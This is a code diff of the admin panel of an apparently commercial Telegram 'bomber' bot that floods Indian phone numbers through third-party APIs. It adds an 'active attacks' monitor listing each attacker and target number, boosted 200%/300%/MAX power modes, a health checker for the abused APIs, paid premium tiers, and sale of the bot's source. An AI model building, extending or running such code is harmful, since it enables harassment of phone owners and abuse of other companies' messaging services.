-            "<code>add @channel [https://t.me/+invite]</code>\n"
-            "<code>add -1001234567890 https://t.me/+invite</code>\n"
-            "<code>remove @channel</code>\n"
-            "⚠️ For private channels, MUST include invite link.",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-
-    elif data == "adm_broadcast":
-        bomber.user_states[user_id] = {"step": "admin_broadcast_text"}
-        await safe_edit(
-            query,
-            "📣 <b>BROADCAST MESSAGE</b>\nSend the message text you want to broadcast to all active users:",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-
-    elif data == "adm_vouchers":
-        vouchers = bomber.db.list_vouchers()
-        active = sum(1 for v in vouchers if int(v["uses_left"] or 0) > 0)
-        text = (
-            "🎟 <b>VOUCHER MANAGER</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            f"Total Vouchers: <b>{len(vouchers)}</b>\n"
-            f"Active (uses left): <b>{active}</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Generate voucher codes users redeem for coins."
-        )
-        rows = [
-            [InlineKeyboardButton("➕ Generate Voucher", callback_data="adm_gen_voucher")],
-            [InlineKeyboardButton("📋 List All Vouchers", callback_data="adm_list_vouchers")],
-            [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
-        ]
-        await safe_edit(query, text, InlineKeyboardMarkup(rows))
-
-    elif data == "adm_gen_voucher":
-        bomber.user_states[user_id] = {"step": "admin_gen_voucher"}
-        await safe_edit(
-            query,
-            "➕ <b>GENERATE VOUCHER</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Send in format:\n<code>coins uses [days]</code>\n\n"
-            "<b>Examples:</b>\n<code>100 5 7</code>\n<code>50 1</code>",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Vouchers", callback_data="adm_vouchers")]]),
-        )
-
-    elif data == "adm_list_vouchers":
-        vouchers = bomber.db.list_vouchers()
-        if not vouchers:
-            text = "📋 <b>NO VOUCHERS</b>"
-        else:
-            lines = ["📋 <b>ALL VOUCHERS</b>", "━━━━━━━━━━━━━━━━━━━━"]
-            for v in vouchers[:20]:
-                exp = "Never"
-                if v["expiry_date"]:
-                    try:
-                        exp_dt = datetime.fromisoformat(v["expiry_date"])
-                        exp = exp_dt.strftime("%Y-%m-%d")
-                    except Exception:
-                        pass
-                status = "✅" if int(v["uses_left"] or 0) > 0 else "❌"
-                lines.append(f"{status} <code>{v['code']}</code> | {v['coins']}c | {v['uses_left']} uses | exp: {exp}")
-            if len(vouchers) > 20:
-                lines.append(f"\n<i>... and {len(vouchers) - 20} more</i>")
-            text = "\n".join(lines)
-        await safe_edit(
-            query, text,
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Vouchers", callback_data="adm_vouchers")]]),
-        )
-
-    elif data == "adm_give_coins":
-        bomber.user_states[user_id] = {"step": "admin_give_coins"}
-        await safe_edit(
-            query,
-            "🪙 <b>GIVE COINS</b>\n"
-            "Send: <code>&lt;user_id&gt; &lt;amount&gt;</code>",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-
-    elif data == "adm_prices":
-        p10 = bomber.db.get_setting("price_10day", "₹50")
-        p30 = bomber.db.get_setting("price_30day", "₹150")
-        p365 = bomber.db.get_setting("price_365day", "₹500")
-        psrc = bomber.db.get_setting("price_bot_src", "₹2000")
-        text = (
-            "💰 <b>PRICES & SHOP SETTINGS</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            f"🔥 10 Days: <b>{p10}</b>\n"
-            f"⚡ 30 Days: <b>{p30}</b>\n"
-            f"☢️ 365 Days: <b>{p365}</b>\n"
-            f"💻 Bot SRC: <b>{psrc}</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Send in format:\n"
-            "<code>10day ₹99</code>\n"
-            "<code>30day ₹299</code>\n"
-            "<code>365day ₹999</code>\n"
-            "<code>botsrc ₹3000</code>"
-        )
-        bomber.user_states[user_id] = {"step": "admin_edit_price"}
-        await safe_edit(
-            query, text,
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-
-    elif data == "adm_powers":
-        p200 = "✅ ON" if bomber.db.get_setting("premium_200_enabled", "1") == "1" else "❌ OFF"
-        p300 = "✅ ON" if bomber.db.get_setting("premium_300_enabled", "0") == "1" else "❌ OFF"
-        text = (
-            "⚡ <b>POWER MODE SETTINGS</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Premium users always have 100%.\n"
-            "Toggle which extra modes they can use:\n\n"
-            f"⚡⚡ 200% Boosted: {p200}\n"
-            f"⚡⚡⚡ 300% Overdrive: {p300}\n\n"
-            "👑 Owner always has all modes including OWNER MAX.\n"
-        )
-        rows = [
-            [InlineKeyboardButton(
-                f"⚡⚡ 200% — {'Turn OFF' if p200 == '✅ ON' else 'Turn ON'}",
-                callback_data="adm_toggle_p200",
-            )],
-            [InlineKeyboardButton(
-                f"⚡⚡⚡ 300% — {'Turn OFF' if p300 == '✅ ON' else 'Turn ON'}",
-                callback_data="adm_toggle_p300",
-            )],
-            [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
-        ]
-        await safe_edit(query, text, InlineKeyboardMarkup(rows))
-
-    elif data == "adm_toggle_p200":
-        cur = bomber.db.get_setting("premium_200_enabled", "1")
-        new = "0" if cur == "1" else "1"
-        bomber.db.set_setting("premium_200_enabled", new)
-        await _handle_admin_callback(update, context, query, "adm_powers", user_id)
-
-    elif data == "adm_toggle_p300":
-        cur = bomber.db.get_setting("premium_300_enabled", "0")
-        new = "0" if cur == "1" else "1"
-        bomber.db.set_setting("premium_300_enabled", new)
-        await _handle_admin_callback(update, context, query, "adm_powers", user_id)
-
-    elif data == "adm_maintenance":
-        on = bomber.db.is_maintenance()
-        text = (
-            "🛠 <b>MAINTENANCE MODE</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            f"Current: <b>{'🟠 ON' if on else '🟢 OFF'}</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "When ON: only admin can use the bot. Users see maintenance message.\n"
-            "When OFF: bot broadcasts 'back online' message to all users."
-        )
-        rows = [
-            [InlineKeyboardButton(
-                "🟢 Turn OFF + Broadcast Online" if on else "🟠 Turn ON Maintenance",
-                callback_data="adm_maint_off" if on else "adm_maint_on",
-            )],
-            [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
-        ]
-        await safe_edit(query, text, InlineKeyboardMarkup(rows))
-
-    elif data == "adm_maint_on":
-        bomber.db.set_maintenance(True)
-        await safe_edit(
-            query,
-            "🟠 <b>Maintenance Mode is now ON.</b>\n\nNon-admin users will see the maintenance message.",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-
-    elif data == "adm_maint_off":
-        bomber.db.set_maintenance(False)
-        await safe_edit(
-            query,
-            "🟢 <b>Maintenance Mode is now OFF.</b>\n\nBroadcasting to all users that bot is back online...",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-        asyncio.create_task(_broadcast_back_online(context))
-
-    elif data == "adm_check_apis":
-        if not ALL_APIS:
-            await safe_edit(
-                query,
-                "🔍 <b>API CHECKER</b>\n\n❌ No APIs configured yet. Add APIs to ALL_APIS in the code.",
-                InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-            )
-            return
-        msg = await query.message.reply_text(
-            f"🔍 Checking {len(ALL_APIS)} APIs... This may take a minute.",
-        )
-        await safe_edit(
-            query,
-            f"🔍 <b>API Checker running</b>\nChecking {len(ALL_APIS)} APIs — see separate message for progress.",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
-        asyncio.create_task(_run_api_checker(context, msg))
-
-    elif data == "adm_download_db":
-        try:
-            report_text = bomber.db.get_readable_dump()
-            file_bytes = io.BytesIO(report_text.encode("utf-8"))
-            fname = f"stallion_report_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
-            file_bytes.name = fname
-            await query.message.reply_document(
-                document=InputFile(file_bytes, filename=fname),
-                caption=(
-                    "📄 <b>Database Report (Readable)</b>\n"
-                    f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-                    "Sections: Summary → Settings → Users → Premium → Banned → "
-                    "Protected → Channels → Vouchers → Redemptions → Logs → API status"
-                ),
+            await query.edit_message_text(
+                text,
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
                 parse_mode="HTML",
             )
-        except Exception as e:
-            await query.message.reply_text(f"❌ Failed to export report: {e}")
 
-    elif data == "adm_backup_now":
-        ok, details = hosting.backup_now("chore(db): manual backup from admin panel", force=True)
-        prefix = "✅" if ok else "❌"
-        await safe_edit(
-            query,
-            f"{prefix} <b>GitHub Backup Result</b>\n{details}",
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
+        elif data == "adm_backup_now":
+            ok, details = hosting.backup_now("chore(db): manual backup from admin panel", force=True)
+            prefix = "✅" if ok else "❌"
+            await query.edit_message_text(
+                f"{prefix} <b>GitHub Backup Result</b>\n{details}",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
 
-    elif data == "adm_dbinfo":
-        local_kb = round(os.path.getsize(DB_NAME) / 1024, 2) if os.path.exists(DB_NAME) else 0
-        last_ok = hosting._state["last_ok"].strftime("%Y-%m-%d %H:%M:%S UTC") if hosting._state["last_ok"] else "never"
-        text = (
-            "🗄 <b>DATABASE & GITHUB SYNC INFO</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            f"• <b>Enabled:</b> {'✅ Yes' if hosting.is_active() else '❌ No'}\n"
-            f"• <b>Repo:</b> <code>{hosting.GH_REPO or 'none'}</code> ({hosting.GH_BRANCH})\n"
-            f"• <b>Remote Path:</b> <code>{hosting._resolve_gh_path()}</code>\n"
-            f"• <b>Local Size:</b> {local_kb} KB\n"
-            f"• <b>Dirty Flag:</b> {'🟡 Yes' if hosting._dirty.is_set() else '🟢 Clean'}\n"
-            f"• <b>Total Pushes:</b> {hosting._state['pushes']}\n"
-            f"• <b>Last Backup:</b> {last_ok}\n"
-            f"• <b>Last SHA:</b> <code>{hosting._state['sha'] or 'none'}</code>\n"
-            f"• <b>Last Status:</b> {hosting._state['last_msg']}\n"
-            "━━━━━━━━━━━━━━━━━━━━"
-        )
-        await safe_edit(
-            query, text,
-            InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
-        )
+        elif data == "adm_dbinfo":
+            local_kb = round(os.path.getsize(DB_NAME) / 1024, 2) if os.path.exists(DB_NAME) else 0
+            last_ok = hosting._state["last_ok"].strftime("%Y-%m-%d %H:%M:%S UTC") if hosting._state["last_ok"] else "never"
+            text = (
+                "🗄 <b>DATABASE & GITHUB SYNC INFO</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                f"• <b>Enabled:</b> {'✅ Yes' if hosting.is_active() else '❌ No'}\n"
+                f"• <b>Repo:</b> <code>{hosting.GH_REPO or 'none'}</code> ({hosting.GH_BRANCH})\n"
+                f"• <b>Remote Path:</b> <code>{hosting._resolve_gh_path()}</code>\n"
+                f"• <b>Local Size:</b> {local_kb} KB\n"
+                f"• <b>Dirty Flag:</b> {'🟡 Yes' if hosting._dirty.is_set() else '🟢 Clean'}\n"
+                f"• <b>Total Pushes:</b> {hosting._state['pushes']}\n"
+                f"• <b>Last Backup:</b> {last_ok}\n"
+                f"• <b>Last SHA:</b> <code>{hosting._state['sha'] or 'none'}</code>\n"
+                f"• <b>Last Status:</b> {hosting._state['last_msg']}\n"
+                "━━━━━━━━━━━━━━━━━━━━"
+            )
+            await query.edit_message_text(
+                text,
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
 
+        elif data == "adm_active_attacks":
+            snap = bomber.get_active_attacks_snapshot()
+            if not snap:
+                await query.edit_message_text(
+                    "🚀 <b>ACTIVE ATTACKS</b>\n\n✅ No attacks currently running.",
+                    reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                    parse_mode="HTML",
+                )
+                return
+            lines = ["🚀 <b>ACTIVE ATTACKS</b>", "━━━━━━━━━━━━━━━━━━━━"]
+            rows = []
+            for a in snap:
+                lines.append(
+                    f"• uid:<code>{a['user_id']}</code> @{a['username'] or '—'} → +91 <code>{a['phone']}</code>\n"
+                    f"  ├ Started: {a['started_at']}\n"
+                    f"  ├ Elapsed: {a['elapsed']}s / {a['duration']*60}s\n"
+                    f"  ├ Remaining: {a['remaining']}s\n"
+                    f"  └ ✅{a['success']} ❌{a['failed']} | ⚡{a['power']}%"
+                )
+                rows.append([InlineKeyboardButton(
+                    f"🛑 Stop uid:{a['user_id']} → +91{a['phone']}",
+                    callback_data=f"stop_atk_{a['user_id']}",
+                )])
+            rows.append([InlineKeyboardButton("🔄 Refresh", callback_data="adm_active_attacks")])
+            rows.append([InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")])
+            await query.edit_message_text(
+                "\n".join(lines),
+                reply_markup=InlineKeyboardMarkup(rows),
+                parse_mode="HTML",
+            )
 
-async def _run_api_checker(context, status_msg):
-    """Test each API with a dummy number and report results."""
-    results = []
-    session = None
-    try:
-        connector = aiohttp.TCPConnector(limit=50, limit_per_host=10)
-        session = aiohttp.ClientSession(connector=connector)
-        for api in ALL_APIS:
-            name = api.get("name", "unknown")
-            url_raw = api.get("url", "")
-            try:
-                test_phone = "9999999999"
-                url, method, headers, data = bomber._prepare_request(api, test_phone, 1)
-            except Exception as e:
-                results.append((name, str(url_raw)[:60], False, 0, f"prepare_error: {e}", 0))
-                bomber.db.save_api_status(name, str(url_raw)[:200], False, 0, f"prepare_error: {e}", 0)
-                continue
+        elif data == "adm_banned_list":
+            banned = bomber.db.get_banned_users()
+            if not banned:
+                await query.edit_message_text(
+                    "🚫 <b>BANNED USERS</b>\n\n✅ Nobody is banned.",
+                    reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                    parse_mode="HTML",
+                )
+                return
+            lines = ["🚫 <b>BANNED USERS</b>", "━━━━━━━━━━━━━━━━━━━━"]
+            rows = []
+            for u in banned:
+                lines.append(f"• uid:<code>{u['user_id']}</code> @{u['username'] or '—'} ({u['first_name'] or ''})")
+                rows.append([InlineKeyboardButton(
+                    f"✅ Unban {u['user_id']}",
+                    callback_data=f"unban_uid_{u['user_id']}",
+                )])
+            rows.append([InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")])
+            await query.edit_message_text(
+                "\n".join(lines),
+                reply_markup=InlineKeyboardMarkup(rows),
+                parse_mode="HTML",
+            )
 
-            t0 = time.time()
-            try:
-                timeout = aiohttp.ClientTimeout(total=10)
-                if method == "POST":
-                    if isinstance(data, dict):
-                        async with session.post(url, headers=headers, json=data, timeout=timeout) as resp:
-                            sc = resp.status
-                            ok = sc in (200, 201, 202, 204)
-                    else:
-                        async with session.post(url, headers=headers, data=data, timeout=timeout) as resp:
-                            sc = resp.status
-                            ok = sc in (200, 201, 202, 204)
-                else:
-                    async with session.get(url, headers=headers, timeout=timeout) as resp:
-                        sc = resp.status
-                        ok = sc in (200, 201, 202, 204)
-                latency = int((time.time() - t0) * 1000)
-                results.append((name, url[:60], ok, sc, "", latency))
-                bomber.db.save_api_status(name, url[:200], ok, sc, "", latency)
-            except Exception as e:
-                latency = int((time.time() - t0) * 1000)
-                err = str(e)[:200]
-                results.append((name, url[:60], False, 0, err, latency))
-                bomber.db.save_api_status(name, url[:200], False, 0, err, latency)
-            await asyncio.sleep(0.2)
+        elif data.startswith("unban_uid_"):
+            tid = int(data.replace("unban_uid_", ""))
+            bomber.db.set_ban_status(tid, False)
+            # Refresh banned list
+            await handle_admin_callback(query, context, "adm_banned_list", user_id)
+
+        elif data == "adm_premium_list":
+            prem = bomber.db.get_premium_users()
+            if not prem:
+                await query.edit_message_text(
+                    "💎 <b>PREMIUM USERS</b>\n\n✅ Nobody is premium.",
+                    reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                    parse_mode="HTML",
+                )
+                return
+            lines = ["💎 <b>PREMIUM USERS</b>", "━━━━━━━━━━━━━━━━━━━━"]
+            rows = []
+            for u in prem:
+                exp = u["premium_expiry"] or "—"
+                lines.append(f"• uid:<code>{u['user_id']}</code> @{u['username'] or '—'} → {exp}")
+                rows.append([InlineKeyboardButton(
+                    f"🗑 Revoke {u['user_id']}",
+                    callback_data=f"revoke_uid_{u['user_id']}",
+                )])
+            rows.append([InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")])
+            await query.edit_message_text(
+                "\n".join(lines),
+                reply_markup=InlineKeyboardMarkup(rows),
+                parse_mode="HTML",
+            )
+
+        elif data.startswith("revoke_uid_"):
+            tid = int(data.replace("revoke_uid_", ""))
+            bomber.db.revoke_premium(tid)
+            await handle_admin_callback(query, context, "adm_premium_list", user_id)
+
+        elif data == "adm_power_menu":
+            rows = [
+                [InlineKeyboardButton("⚙️ Set Power Modes for User", callback_data="adm_set_power")],
+                [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
+            ]
+            text = (
+                "⚡ <b>POWER MODES MANAGEMENT</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "Configure which power multipliers each premium user can select.\n\n"
+                "• <b>100%</b> — Always available\n"
+                "• <b>200%</b> — Can be granted\n"
+                "• <b>300%</b> — Can be granted\n"
+                "• <b>MAX</b> — Owner-only (automatic)\n\n"
+                "Tap 'Set Power Modes' and send:\n"
+                "<code>&lt;user_id&gt; &lt;mode1,mode2&gt;</code>\n"
+                "Example: <code>123456789 100,200,300</code>"
+            )
+            await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(rows), parse_mode="HTML")
+
+        elif data == "adm_set_power":
+            bomber.user_states[user_id] = {"step": "admin_set_power"}
+            await query.edit_message_text(
+                "⚡ <b>SET POWER MODES</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "Send: <code>&lt;user_id&gt; &lt;mode1,mode2,...&gt;</code>\n\n"
+                "Example: <code>123456789 100,200,300</code>\n"
+                "Modes available: 100, 200, 300",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Power Menu", callback_data="adm_power_menu")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_protect_menu":
+            protected = bomber.db.get_protected_numbers()
+            listing = ", ".join(f"<code>{r['phone']}</code>" for r in protected[:15]) or "None"
+            bomber.user_states[user_id] = {"step": "admin_toggle_protect"}
+            await query.edit_message_text(
+                "🛡 <b>NUMBER PROTECTION</b>\n"
+                f"Protected: {listing}\n\n"
+                "Send a <b>10-digit number</b> to toggle protection:",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_vip_menu":
+            bomber.user_states[user_id] = {"step": "admin_vip_action"}
+            await query.edit_message_text(
+                "💎 <b>GRANT / REVOKE PREMIUM</b>\n"
+                "Send: <code>&lt;user_id&gt; &lt;days&gt;</code> to grant/extend\n"
+                "Or send: <code>revoke &lt;user_id&gt;</code> to remove access.",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_ban_menu":
+            bomber.user_states[user_id] = {"step": "admin_ban_action"}
+            await query.edit_message_text(
+                "🔨 <b>BAN / UNBAN USER</b>\n"
+                "Send: <code>ban &lt;user_id&gt;</code> or <code>unban &lt;user_id&gt;</code>",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_channels_menu":
+            chs = bomber.db.get_force_channels()
+            ch_lines = []
+            for c in chs:
+                kind = "📢 Channel" if str(c["chat_id"]).startswith("-100") else "👥 Group/Channel"
+                ch_lines.append(f"• {kind} <b>{c['title']}</b> (<code>{c['chat_id']}</code>)")
+            if not ch_lines:
+                ch_lines = ["None configured."]
+            bomber.user_states[user_id] = {"step": "admin_channel_action"}
+            await query.edit_message_text(
+                "📢 <b>FORCE JOIN CHANNELS / GROUPS</b>\n"
+                + "\n".join(ch_lines)
+                + "\n\nSend:\n"
+                "<code>add @channel</code> or <code>add -100xxxxxxxxx</code>\n"
+                "<code>remove @channel</code> or <code>remove -100xxxxxxxxx</code>\n\n"
+                "💡 Groups can be added using their numeric ID (e.g., <code>-1001234567890</code>)",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_broadcast":
+            bomber.user_states[user_id] = {"step": "admin_broadcast_text"}
+            await query.edit_message_text(
+                "📣 <b>BROADCAST MESSAGE</b>\nSend the message text you want to broadcast to all active users:",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_vouchers":
+            vouchers = bomber.db.list_vouchers()
+            active = sum(1 for v in vouchers if int(v["uses_left"] or 0) > 0)
+            text = (
+                "🎟 <b>VOUCHER MANAGER</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                f"Total Vouchers: <b>{len(vouchers)}</b>\n"
+                f"Active (uses left): <b>{active}</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "Generate voucher codes that users redeem for coins."
+            )
+            rows = [
+                [InlineKeyboardButton("➕ Generate Voucher", callback_data="adm_gen_voucher")],
+                [InlineKeyboardButton("📋 List All Vouchers", callback_data="adm_list_vouchers")],
+                [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
+            ]
+            await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(rows), parse_mode="HTML")
+
+        elif data == "adm_gen_voucher":
+            bomber.user_states[user_id] = {"step": "admin_gen_voucher"}
+            await query.edit_message_text(
+                "➕ <b>GENERATE VOUCHER</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "Send: <code>coins uses [days]</code>\n\n"
+                "<b>Examples:</b>\n"
+                "<code>100 5 7</code> → 100 coins, 5 uses, expires in 7 days\n"
+                "<code>50 1</code> → 50 coins, single use, no expiry",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Vouchers", callback_data="adm_vouchers")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_list_vouchers":
+            vouchers = bomber.db.list_vouchers()
+            if not vouchers:
+                text = "📋 <b>NO VOUCHERS</b>\n\nGenerate one with 'Generate Voucher'."
+            else:
+                lines = ["📋 <b>ALL VOUCHERS</b>", "━━━━━━━━━━━━━━━━━━━━"]
+                for v in vouchers[:20]:
+                    exp = "Never"
+                    if v["expiry_date"]:
+                        try:
+                            exp_dt = datetime.fromisoformat(v["expiry_date"])
+                            exp = exp_dt.strftime("%Y-%m-%d")
+                        except Exception:
+                            pass
+                    status = "✅" if int(v["uses_left"] or 0) > 0 else "❌"
+                    lines.append(
+                        f"{status} <code>{v['code']}</code> | {v['coins']}c | {v['uses_left']} uses | exp: {exp}"
+                    )
+                if len(vouchers) > 20:
+                    lines.append(f"\n<i>... and {len(vouchers) - 20} more</i>")
+                text = "\n".join(lines)
+            await query.edit_message_text(
+                text,
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Vouchers", callback_data="adm_vouchers")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_give_coins":
+            bomber.user_states[user_id] = {"step": "admin_give_coins"}
+            await query.edit_message_text(
+                "🪙 <b>GIVE COINS</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "Send: <code>&lt;user_id&gt; &lt;amount&gt;</code>\n"
+                "Example: <code>123456789 50</code>",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_prices":
+            lines = ["💰 <b>PURCHASE PRICES</b>", "━━━━━━━━━━━━━━━━━━━━"]
+            for key, pkg in PURCHASE_CATALOG.items():
+                lines.append(f"• <code>{key}</code> — {pkg['name']} → <b>{bomber.db.get_price(key)}</b>")
+            lines.extend([
+                "",
+                "Tap 'Set Price' to update any price.",
+                "Send: <code>&lt;key&gt; &lt;new_price&gt;</code>",
+                "Example: <code>pkg_10 ₹75</code>",
+            ])
+            rows = [
+                [InlineKeyboardButton("✏️ Set Price", callback_data="adm_set_price")],
+                [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
+            ]
+            await query.edit_message_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(rows), parse_mode="HTML")
+
+        elif data == "adm_set_price":
+            bomber.user_states[user_id] = {"step": "admin_set_price"}
+            keys = ", ".join(PURCHASE_CATALOG.keys())
+            await query.edit_message_text(
+                "✏️ <b>SET PRICE</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "Send: <code>&lt;item_key&gt; &lt;new_price&gt;</code>\n\n"
+                f"Available keys: <code>{keys}</code>\n\n"
+                "Example: <code>pkg_10 ₹75</code>",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Prices", callback_data="adm_prices")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "adm_check_apis":
+            if not ALL_APIS:
+                await query.edit_message_text(
+                    "❌ No APIs configured.",
+                    reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                )
+                return
+            await query.edit_message_text(
+                f"🔍 Testing {len(ALL_APIS)} APIs... Please wait.\n"
+                "The result will be sent as a .txt file.",
+                parse_mode="HTML",
+            )
+            working, broken = await bomber.check_apis()
+            txt_lines = ["=" * 72, "API HEALTH CHECK REPORT",
+                         f"Generated : {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
+                         f"Total     : {len(ALL_APIS)}",
+                         f"Working   : {len(working)}",
+                         f"Broken    : {len(broken)}",
+                         "=" * 72,
+                         "\n\n[ ✅ WORKING APIs ]"]
+            if not working:
+                txt_lines.append("  (none)")
+            for w in working:
+                txt_lines.append(f"  ✓ {w['name']:40s} | status:{w['status']}")
+            txt_lines.append("\n\n[ ❌ BROKEN APIs ]")
+            if not broken:
+                txt_lines.append("  (none)")
+            for b in broken:
+                txt_lines.append(f"  ✗ {b['name']:40s} | status:{b['status']} | error:{b['error']}")
+            txt = "\n".join(txt_lines)
+            bio = io.BytesIO(txt.encode("utf-8"))
+            bio.name = f"api_check_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+            await context.bot.send_document(
+                chat_id=user_id,
+                document=bio,
+                caption=f"✅ Working: {len(working)} | ❌ Broken: {len(broken)} | Total: {len(ALL_APIS)}",
+            )
+
+        elif data == "adm_maintenance":
+            current = "ON" if bomber.db.is_maintenance() else "OFF"
+            rows = [
+                [InlineKeyboardButton("🛠 Turn ON", callback_data="maint_on")],
+                [InlineKeyboardButton("✅ Turn OFF", callback_data="maint_off")],
+                [InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")],
+            ]
+            await query.edit_message_text(
+                f"🛠 <b>MAINTENANCE MODE</b>\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n"
+                f"Current status: <b>{current}</b>\n\n"
+                f"• When ON: non-admin users are blocked.\n"
+                f"• When OFF: users are notified the bot is back online.",
+                reply_markup=InlineKeyboardMarkup(rows),
+                parse_mode="HTML",
+            )
+
+        elif data == "maint_on":
+            bomber.db.set_maintenance(True)
+            await query.edit_message_text(
+                "🛠 <b>Maintenance Mode ENABLED</b>\n\n"
+                "Non-admin users are now blocked from the bot.",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Maintenance", callback_data="adm_maintenance")]]),
+                parse_mode="HTML",
+            )
+
+        elif data == "maint_off":
+            bomber.db.set_maintenance(False)
+            await query.edit_message_text(
+                "✅ <b>Maintenance Mode DISABLED</b>\n\n"
+                "Broadcasting 'Bot is back online' to all users...",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Maintenance", callback_data="adm_maintenance")]]),
+                parse_mode="HTML",
+            )
+            await broadcast_back_online(context.bot)
+
+        elif data == "adm_export_db":
+            await query.edit_message_text("📥 Generating DB export...")
+            txt = bomber.db.export_to_text()
+            bio = io.BytesIO(txt.encode("utf-8"))
+            bio.name = f"stallion_db_export_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+            await context.bot.send_document(
+                chat_id=user_id,
+                document=bio,
+                caption="📄 Full database export",
+            )
+            await context.bot.send_message(
+                chat_id=user_id,
+                text="✅ Export sent. Use the button below to return to admin panel.",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+            )
+
     except Exception as e:
